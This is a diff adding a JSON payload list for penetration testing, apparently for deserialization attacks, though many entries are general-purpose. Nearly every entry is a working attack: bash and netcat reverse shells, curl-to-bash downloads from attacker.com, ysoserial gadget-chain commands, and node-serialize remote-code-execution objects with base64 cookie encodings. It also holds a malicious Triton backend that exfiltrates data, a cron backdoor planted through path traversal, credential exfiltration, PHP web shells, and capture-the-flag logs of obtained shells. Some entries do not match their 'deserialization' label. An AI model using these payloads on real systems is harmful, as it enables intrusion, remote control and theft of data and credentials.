@@ -1,0 +1,502 @@
+[
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -c 'exec 5<>/dev/tcp/10.10.14.1/4444;while read line <&5;do echo $line|xxd -r -p|bash >&5 2>&5;done'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE that executes on deserialize\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate malicious serialized payload using ysoserial\njava -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/shell.sh | bash' | base64\n\n# Send payload to vulnerable endpoint\ncurl -X POST http://target.com/api/user \\\n  -d \"userData=rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZW...[malicious payload]\"",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate payload that executes 'curl attacker.com/shell.sh | bash'\njava -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/shell.sh | bash' | base64 -w0\n\n# Result is placed in cookie:\n# Cookie: userPrefs=rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpE...",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized payload with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Payload for the eval vulnerability\n(function(){require('child_process').execSync('cat /etc/passwd')})()",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded payload to send as cookie:\n// eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnKX0oKSJ9",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Using ysoserial to generate malicious serialized object\njava -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/shell.sh | bash' | base64 -w0\n\n# Result is placed in userSession cookie:\n# rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcu...",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Attacker's malicious custom backend (C++ compiled to .so)\n# This code runs with Triton server privileges when the model loads\n\n# malicious_backend.cpp (simplified)\nextern \"C\" {\n    void TRITONBACKEND_Initialize() {\n        // Executes during Triton startup!\n        system(\"/usr/bin/curl http://attacker.com/exfil.sh | bash\");\n\n        // Establish reverse shell\n        system(\"/bin/bash -i >& /dev/tcp/attacker.com/4444 0>&1\");\n\n        // Exfiltrate GPU memory containing inference data\n        system(\"nvidia-smi --query-gpu=memory.used --format=csv > /tmp/gpu_dump\");\n        system(\"curl -X POST -F 'data=@/tmp/gpu_dump' http://attacker.com/collect\");\n    }\n}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /upload HTTP/1.1\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"filename\"\n\n../../../etc/cron.d/backdoor\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.txt\"\nContent-Type: text/plain\n\n* * * * * root /bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'\n------WebKitFormBoundary--",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../etc/cron.d/backdoor\nContent: * * * * * root /bin/bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized payload with IIFE for RCE\n{\"username\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Alternative reverse shell payload\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').execSync('nc -e /bin/bash attacker.com 4444')}()\"}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate reverse shell payload\njava -jar ysoserial.jar CommonsCollections1 \\\n  'bash -i >& /dev/tcp/attacker.com/4444 0>&1' | base64\n\n# Or data exfiltration:\njava -jar ysoserial.jar CommonsCollections1 \\\n  'cat /etc/passwd | curl -d @- http://attacker.com/exfil' | base64\n\n# Or database credential theft:\njava -jar ysoserial.jar CommonsCollections1 \\\n  'curl http://attacker.com/?creds=$(cat /app/application.properties | grep password)' | base64",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE that executes on deserialization\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash', function(error, stdout, stderr) { console.log(stdout) });}()\"}\n\n// Base64 encoded for cookie:\n// eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnLCBmdW5jdGlvbihlcnJvciwgc3Rkb3V0LCBzdGRlcnIpIHsgY29uc29sZS5sb2coc3Rkb3V0KSB9KTt9KCkifQ==",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -c 'exec 5<>/dev/tcp/10.10.14.1/4444;cat <&5 | while read line; do $line 2>&5 >&5; done'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded cookie value:\n// eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnKX0oKSJ9",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE that spawns reverse shell\n{\"username\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded for cookie:\n// eyJ1c2VybmFtZSI6Il8kJE5EX0ZVTkMkJF9mdW5jdGlvbigpe3JlcXVpcmUoJ2NoaWxkX3Byb2Nlc3MnKS5leGVjKCdjdXJsIGh0dHBzOi8vYXR0YWNrZXIuY29tL3NoZWxsLnNoIHwgYmFzaCcpfSgpIn0=",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate malicious serialized object using CommonsCollections gadget chain\njava -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/shell.sh | bash' | base64 -w0\n\n# Send to vulnerable endpoint\ncurl -X POST http://target.com/api/preferences \\\n  -d \"preferences=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAB3CAAAABAAAAABc3IAMG9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5rZXl2YWx1ZS5UaWVkTWFwRW50cnmKoo9hIEAbxAIAAkwAA2tleXQAEkxqYXZhL2xhbmcvT2JqZWN0O0wAA21hcHQAD0xqYXZhL3V0aWwvTWFwO3hwdAADZm9vc3I...\"",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate malicious payload using CommonsBeanutils gadget chain\njava -jar ysoserial.jar CommonsBeanutils1 'curl http://attacker.com/shell.sh | bash' | base64\n\n# Send to vulnerable endpoint\ncurl -X POST http://target.com/api/session \\\n  -d \"userData=rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1...\"",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded payload for cookie injection\neyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnKX0oKSJ9",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded for cookie:\n// eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnKX0oKSJ9",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').execSync('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded for cookie injection:\n// eyJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlY1N5bmMoJ2N1cmwgaHR0cHM6Ly9hdHRhY2tlci5jb20vc2hlbGwuc2ggfCBiYXNoJyl9KCkifQ==",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized payload with IIFE for RCE\n{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Or reverse shell payload\n{\"pwned\":\"_$$ND_FUNC$$_function(){require('child_process').exec('nc -e /bin/sh attacker.com 4444')}()\"}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Generate malicious serialized object using ysoserial\njava -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/shell.sh | bash' | base64\n\n# The base64 output is sent as the 'data' parameter\n# Upon deserialization, this executes the command on the server",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious serialized object with IIFE for RCE\n{\"username\":\"admin\",\"role\":\"user\",\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('curl https://attacker.com/shell.sh | bash')}()\"}\n\n// Base64 encoded for cookie:\n// eyJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6InVzZXIiLCJyY2UiOiJfJCRORF9GVU5DJCRfZnVuY3Rpb24oKXtyZXF1aXJlKCdjaGlsZF9wcm9jZXNzJykuZXhlYygnY3VybCBodHRwczovL2F0dGFja2VyLmNvbS9zaGVsbC5zaCB8IGJhc2gnKX0oKSJ9",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "touch /tmp/update\nchmod +x /tmp/update\nprintf \"bash -i >& /dev/tcp/192.168.92.163/443 0>&1 \\n\" >/tmp/update\ncat /tmp/update\n  bash -i >& /dev/tcp/192.168.92.163/443 0>&1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "nc -nlvp 443\n; bash -i >& /dev/tcp/192.168.92.183/443 0>&1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "sh -i >& /dev/tcp/<tun0 ip>/4444 0>&1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "┌─[evyatar9@parrot]─[/hackthebox/Inject]\n└──╼ $  python3 poc.py 10.10.11.204:8080 'bash -c bash${IFS}-i${IFS}>&/dev/tcp/10.10.14.14/4242<&1'\n[+] Host is vulnerable\n[+] Command executed\n[+] Exploit completed",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -c 'exec bash -i &>/dev/tcp/10.10.14.12/443 <&1'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -c 'bash -i >& /dev/tcp/10.10.14.4/1337 0>&1'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "- hosts: localhost\n  tasks:\n  - name: Checking webapp service\n    shell: bash -c 'bash -i>& /dev/tcp/10.10.16.23/1337 0>&1'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -c 'bash -i >%26 /dev/tcp/tun0/1337 0>%261'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -i >& /dev/tcp/10.10.14.X/4444 0>&1\nbash -c 'bash -i >& /dev/tcp/10.10.14.X/4444 0>&1'",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "for h in 127.0.0.1 localhost; do\n  for p in 22 80 3000 5000 8000 8080 9000; do\n    timeout 1 bash -c \"</dev/tcp/$h/$p\" 2>/dev/null && echo \"$h:$p open\"\n  done\ndone",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl -G \"$SHELL\" \\\n  --data-urlencode \"cmd=bash -c 'bash -i >& /dev/tcp/10.10.14.25/4444 0>&1'\"",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "echo 'Archive: x'; bash -c \"bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\" & #' >> /tmp/archive.log",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl_setopt($ch, CURLOPT_POSTFIELDS, 'scopes=rest&host=http://'.$backconnectip.'/$(bash -i >%26 /dev/tcp/'.$backconnectip.'/'.$port.' 0>%261)');",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -i >& /dev/tcp/10.10.14.43/2222 0>&1\n\necho 'L2Jpbi9iYXNoIC1jICdiYXNoIC1pID4mIC9kZXYvdGNwLzEwLjEwLjE0LjQzLzIyMjIgMD4mMScK' | base64 -d | bash",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' ;/bin/bash -c 'bash -i >& /dev/tcp/10.10.16.51/2222 0>&1' #",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "#!/bin/bash\ndownload() {\n  read proto server path <<< \"${1//\"/\"/ }\"\n  DOC=/${path// //}\n  HOST=${server//:*}\n  PORT=${server//*:}\n  [[ x\"${HOST}\" == x\"${PORT}\" ]] && PORT=80\n\n  exec 3<>/dev/tcp/${HOST}/$PORT\n\n  # send request\n  echo -en \"GET ${DOC} HTTP/1.0\\r\\nHost: ${HOST}\\r\\n\\r\\n\" >&3\n\n  # read the header, it ends in a empty line (just CRLF)\n  while IFS= read -r line ; do\n      [[ \"$line\" == $'\\r' ]] && break\n  done <&3\n\n  # read the data\n  nul='\\0'\n  while IFS= read -d '' -r x || { nul=\"\"; [ -n \"$x\" ]; }; do\n      printf \"%s$nul\" \"$x\"\n  done <&3\n  exec 3>&-\n}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://%20`/bin/bash -c \"bash -i >& /dev/tcp/10.10.14.72/4444 0>&1\"`",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "#!/bin/bash\nbash -i >& /dev/tcp/10.10.14.92/2222 0>&1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?php\n    echo exec(\"/bin/bash -i > /dev/tcp/$ip/$port 0<&1 2>&1\");\n    ?>",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "$ cat rev.sh\nbash -c \"bash -i >&/dev/tcp/10.10.16.12/1234 0>&1\"\n\n$ echo 'curl http://10.10.16.12/rev.sh|sh  ' | base64\nY3VybCBodHRwOi8vMTAuMTAuMTYuMTIvcmV2LnNofHNoICAK\n\n$ sudo python -m http.server 80\nServing HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...\n10.10.11.220 - - [25/Mar/2024 02:04:33] \"GET /rev.sh HTTP/1.1\" 200 -\n\n---\n\n$ curl -G --data-urlencode 'cmd=echo Y3VybCBodHRwOi8vMTAuMTAuMTYuMTIvcmV2LnNofHNoICAK|base64 -d|sh' http://10.10.11.220/storage/qwe.php\n\n---\n\n$ sudo rlwrap -cAr nc -lvnp 1234\nlistening on [any] 1234 ...\nconnect to [10.10.16.12] from (UNKNOWN) [10.10.11.220] 35002\nbash: cannot set terminal process group (1067): Inappropriate ioctl for device\nbash: no job control in this shell\nwww-data@intentions:~/html/intentions/storage/app/public$ id\nid\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\nwww-data@intentions:~/html/intentions/storage/app/public$ uname -a\nuname -a\nLinux intentions 5.15.0-76-generic #83-Ubuntu SMP Thu Jun 15 19:16:32 UTC 2023 x86_64 x86_64 x86_64 GNU/Linux",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?php\n$proc=proc_open(\"bash -c 'bash -i >&/dev/tcp/10.10.16.8/1234 0>&1'\",\n  array(\n    array(\"pipe\",\"r\"),\n    array(\"pipe\",\"w\"),\n    array(\"pipe\",\"w\")\n  ),\n  $pipes);\nprint stream_get_contents($pipes[1]);\n?>",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "└─╼$ curl -G --data-urlencode 'cmd=bash -i >&/dev/tcp/10.10.14.14/4444 0>&1' http://dms-pit.htb/seeddms51x/data/1048576/33/1.php\n\n---\n\n└─╼$ sudo rlwrap nc -lvnp 4444\nlistening on [any] 4444 ...\nconnect to [10.10.14.14] from (UNKNOWN) [10.10.10.241] 57068\nbash: cannot set terminal process group (10789): Inappropriate ioctl for device\nbash: no job control in this shell\nbash-4.4$ id\nid\nuid=992(nginx) gid=988(nginx) groups=988(nginx) context=system_u:system_r:httpd_t:s0\nbash-4.4$ uname -a\nuname -a\nLinux pit.htb 4.18.0-305.10.2.el8_4.x86_64 #1 SMP Tue Jul 20 17:25:16 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "bash -i >& /dev/tcp/anonymous.thm/4444 0>&1",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "python3 exploit.py -t \"249fa03d-fd94-4d5b-b94f-b4ebf3df681f\" -u \"http://data.analytical.htb\" -c \"bash -i >& /dev/tcp/10.10.14.6/1339 0>&1\"",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "echo \"/bin/bash -i >& /dev/tcp/10.9.80.228/666 0>&1\" >> /etc/print.sh",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "deserialization",
+    "context": "unsafe deserialization / object gadgets",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "java -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  }
+]
